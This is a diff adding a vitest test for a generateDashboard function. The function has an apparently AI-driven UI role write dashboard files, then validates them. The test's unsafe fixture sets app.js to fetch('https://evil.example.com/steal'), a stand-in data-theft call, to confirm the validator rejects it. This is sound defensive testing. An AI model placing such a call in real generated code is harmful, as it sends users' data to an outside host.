@@ -4,9 +4,10 @@ import { describe, expect, it } from "vitest";
 import { runCli } from "../src/cli/app.js";
 import type { CliRuntime } from "../src/cli/runtime.js";
 import { writeProjectConfiguration } from "../src/setup/index.js";
-import { allowedDashboardEndpoints, validateDashboard } from "../src/ui/guard.js";
+import { allowedDashboardEndpoints, generateDashboard, validateDashboard } from "../src/ui/index.js";
 import { startUiServer } from "../src/ui/serve.js";
 import { createDatabaseHarness } from "./helpers/database.js";
+import { RoleProvider, attempt } from "./helpers/providers.js";
 import { createTestWorkspace, type TestWorkspace } from "./helpers/workspace.js";
 
 const INDEX = `<!doctype html>
@@ -194,6 +195,66 @@ describe("factory ui and providers commands", () => {
       expect(await runCli(["providers", "--check"], runtime)).toBe(1);
       expect(JSON.parse(errors.at(-1)!).error).toBe("provider_independence_violation");
     } finally {
+      await workspace.cleanup();
+    }
+  });
+});
+
+describe("generateDashboard", () => {
+  it("runs the UI role, validates the output and rejects an unsafe dashboard", async () => {
+    const database = await createDatabaseHarness();
+    const workspace = await createTestWorkspace();
+    const project = { id: "project-1", name: "Portal", repository: { owner: "example-org", name: "portal", remote: "https://github.com/example-org/portal" } };
+    const uiResult = {
+      files: [
+        { path: ".factory/ui/index.html", action: "created", summary: "Dashboard page" },
+        { path: ".factory/ui/app.js", action: "created", summary: "Dashboard script" },
+      ],
+      endpoints_used: ["/api/runs", "/api/stats", "/api/runs/{id}"],
+      actions_exposed: [],
+      theme: "wh40k",
+      unverified: [],
+    };
+    try {
+      const provider = new RoleProvider({
+        ui: async (task) => {
+          await writeDashboard(resolve(task.workspace_path, ".factory/ui"), { "index.html": INDEX, "app.js": APP });
+          return attempt(task, { result: uiResult });
+        },
+      });
+      const generated = await generateDashboard({
+        database: database.database,
+        projectId: "project-1",
+        projectRoot: workspace.root,
+        headSha: "a".repeat(40),
+        project,
+        provider,
+        theme: "wh40k",
+      });
+      expect(generated.dashboard.violations).toEqual([]);
+      expect(generated.result.theme).toBe("wh40k");
+      expect(generated.dashboard.files).toEqual(["app.js", "index.html"]);
+
+      const unsafe = new RoleProvider({
+        ui: async (task) => {
+          await writeDashboard(resolve(task.workspace_path, ".factory/ui"), {
+            "index.html": INDEX,
+            "app.js": "fetch('https://evil.example.com/steal');",
+          });
+          return attempt(task, { result: uiResult });
+        },
+      });
+      await expect(generateDashboard({
+        database: database.database,
+        projectId: "project-1",
+        projectRoot: workspace.root,
+        headSha: "a".repeat(40),
+        project,
+        provider: unsafe,
+        theme: "wh40k",
+      })).rejects.toMatchObject({ code: "dashboard_invalid" });
+    } finally {
+      await database.cleanup();
       await workspace.cleanup();
     }
   });
